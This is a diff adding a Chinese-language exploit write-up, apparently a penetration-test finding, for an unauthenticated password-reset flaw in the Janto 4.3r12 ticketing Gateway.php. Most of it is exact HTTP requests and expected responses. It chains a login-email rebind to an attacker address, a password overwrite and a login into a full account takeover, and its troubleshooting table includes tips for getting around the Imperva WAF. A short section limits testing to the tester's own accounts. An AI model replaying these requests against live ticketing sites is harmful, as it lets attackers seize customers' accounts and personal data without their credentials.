@@ -1,0 +1,66 @@
+# Janto 4.3r12 Gateway.php — Nivel=CambioClaveRegistro 匿名改口令（finding#1237）
+
+## 0. 目标与资产
+- 入口：`https://<ticket-host>/repositorios/repo43r12/public/cgi/Gateway.php?Idioma=01&idIdioma=ES&IdTerminalWeb=1&instala=_IBERCAJA&conexiones=0`
+- 组件：Janto 票务系统 4.3r12（repo43r12）CGI Gateway
+- 前置：已知目标买方 `loginRegistroWeb`（登录邮箱）。未知时先走改绑原语（DatosRegistroWeb&modificar=true）。
+
+## 1. 基线（旧口令可用）
+```
+POST /repositorios/repo43r12/public/cgi/Gateway.php?Idioma=01&idIdioma=ES&IdTerminalWeb=1&instala=_IBERCAJA&conexiones=0
+Content-Type: application/x-www-form-urlencoded
+Referer: https://<ticket-host>/janto/main.php
+
+Nivel=IdentificacionWeb&loginRegistroWeb=<TEST_EMAIL>&passwdRegistroWeb=<OLD_PW>
+```
+期望：
+```
+HTTP/1.1 200 OK
+Content-Type: application/xml
+##JSON##[{"loginRegistroWeb":"<TEST_EMAIL>","idUsuarioWeb":"<ID>","ValidaLogin":"<32hex>", ... }]   # 44 字段账号档案
+```
+失败态：`{"MostrarError":true,"Error":"Clave de Usuario Web incorrecta","ErrorCode":"162"}`
+
+## 2. 匿名改口令（免旧口令 / 免 OTP / 免会话）
+```
+POST <同一 URL>
+Content-Type: application/x-www-form-urlencoded
+Referer: https://<ticket-host>/janto/main.php
+
+Nivel=CambioClaveRegistro&idUsuarioWeb=<ID>&loginRegistroWeb=<TEST_EMAIL>&passwdRegistroWeb=<NEW_PW>&NumAutorizacion=&conexiones=
+```
+期望：
+```
+##JSON##[{"Error":"","ErrorCode":"","Nivel":"CambioClaveRegistro", ... }]
+```
+判据：`Error` 与 `ErrorCode` 均为空 → 服务端受理并按 login 定位档案直接写入口令。
+注意：`idUsuarioWeb` 传错（如 999999）仍然成功，说明它不是定位键；反之 `loginRegistroWeb` 伪造则目标不受影响。
+
+## 3. 双判据验证
+- 3a 新口令：`Nivel=IdentificacionWeb&loginRegistroWeb=<TEST_EMAIL>&passwdRegistroWeb=<NEW_PW>` → 200 完整档案 + `ValidaLogin`
+- 3b 旧口令：`...passwdRegistroWeb=<OLD_PW>` → `ErrorCode=162`
+两者同成立 = 口令确被覆盖写（排除缓存/误判）。
+
+## 4. 对照组（同站相近 Nivel 不可用）
+- `Nivel=CambioClaveUsuarioWeb`（=V2）、`Nivel=ConfirmaRegistro`：匿名可调，但对既有档案不产生有效口令（多次尝试恒 162）。
+- 未知 `Nivel`（如 `ZZNoSuchNivel99127`）原样回显 → 存在性对照：`CambioClaveRegistro` 被服务端正常处理，不是统一拦截。
+
+## 5. 完整接管链
+1. （可选）`Nivel=DatosRegistroWeb&modificar=true&idUsuarioWeb=<ID>&loginRegistroWeb=<ATTACKER_EMAIL>&...` → 把目标 login 改到自己邮箱（同库另一条：janto-票务-cgi-gateway-datosregistroweb-...）
+2. `Nivel=CambioClaveRegistro&loginRegistroWeb=<ATTACKER_EMAIL>&passwdRegistroWeb=<NEW_PW>` → 改口令
+3. `Nivel=IdentificacionWeb&loginRegistroWeb=<ATTACKER_EMAIL>&passwdRegistroWeb=<NEW_PW>` → 拿到 ValidaLogin 会话与完整档案
+全过程零旧凭据、零收信环节。
+
+## 6. 安全边界（遵守）
+- 仅在自建/历史测试档案上做写操作；改完写回原口令、原邮箱。
+- 不批量遍历真实客户档案；不以本动作做「全量重置」。
+- 报告中口令一律脱敏。
+
+## 7. 失败原因排查表
+| 现象 | 可能原因 |
+|---|---|
+| 返回非 ##JSON##（HTML 挑战页） | Imperva/代理拦截；改直连源站或解挑战 |
+| 步骤 2 返回 ErrorCode=162 | 该租户关闭此动作，或 login 与档案不精确匹配 |
+| 步骤 2 Error 空但 3a 登录失败 | 新口令被站点口令策略拒绝（长度/字符集） |
+| 3b 旧口令仍可登录 | 目标 login 对不上，写的其实是另一档案 |
+| 试 CambioClaveUsuarioWeb/ConfirmaRegistro | 无效，走错分支 |
